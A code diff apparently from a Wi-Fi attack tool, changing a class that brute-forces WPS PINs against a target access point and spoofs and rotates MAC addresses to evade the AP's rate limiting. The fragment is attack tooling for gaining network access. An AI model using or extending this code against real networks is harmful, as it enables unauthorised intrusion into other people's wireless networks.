@@ -312,13 +312,6 @@ class WpsCampaign(Campaign):
     # ---- the sweep ----------------------------------------------------------
     async def _ensure_session(self) -> bool:
         if self.assoc is None:
-            # The lease entered active monitor as our MAC; a _rotate_mac changes it, so enter it again.
-            rotated = (self._lease is not None and self._lease.active_monitor_mac
-                       and str_to_mac(self._lease.active_monitor_mac) != self.our_mac)
-            if rotated:
-                await self._lease.enter_active_monitor(self.our_mac)
-                if self._lease.active_monitor_mac:
-                    self.our_mac = str_to_mac(self._lease.active_monitor_mac)
             self.assoc = Association(self.iface, self.bssid, self.target.ssid_bytes or b"",
                                      self.channel, our_mac=self.our_mac,
                                      assoc_trailer_ies=wps_assoc_ie(WPS_REQ_REGISTRAR, self.wsc_2_0),
@@ -475,11 +468,10 @@ class WpsCampaign(Campaign):
 
     async def _loop(self) -> None:
         self.status = "running"
-        self._lease = self.array.lease(channel=self.channel, fake_mac=self.our_mac,
+        self._lease = self.array.lease(channel=self.channel, fake_mac=True,
                                        bssid=str_to_mac(self.bssid), ack_tally=self._tx_ack)
         await self._lease.acquire()
-        if self._lease.active_monitor_mac:
-            self.our_mac = str_to_mac(self._lease.active_monitor_mac)
+        self.our_mac = str_to_mac(self._lease.active_monitor_mac)
         name = self.target.ssid or self.bssid
         logger.info("WPS campaign start on %s (mac %s)", name, self.our_mac.hex())
 
@@ -515,7 +507,7 @@ class WpsCampaign(Campaign):
                         )
                         self._save_state()
                         break
-                    self._rotate_mac()
+                    await self._rotate_mac()
                     continue
 
                 pin = self._next_pin()
@@ -740,12 +732,12 @@ class WpsCampaign(Campaign):
         self.transport = None
         self._last_attempt_sig = None
 
-    def _rotate_mac(self) -> None:
-        """Fresh random MAC (+ fresh session). Rate-limit fallback only. The AP is NOT
+    async def _rotate_mac(self) -> None:
+        """Fresh MAC (+ fresh session). Rate-limit fallback only. The AP is NOT
         one-shot-per-MAC (proven on hardware), so this is not part of the normal loop."""
         self._reset_session()
         old = self.our_mac
-        self.our_mac = random_client_mac()
+        self.our_mac = await self._lease.rotate_mac()
         logger.debug("WPS rotated MAC %s -> %s", old.hex(), self.our_mac.hex())
 
     def _attempt_prefix(self, pin: str) -> str:
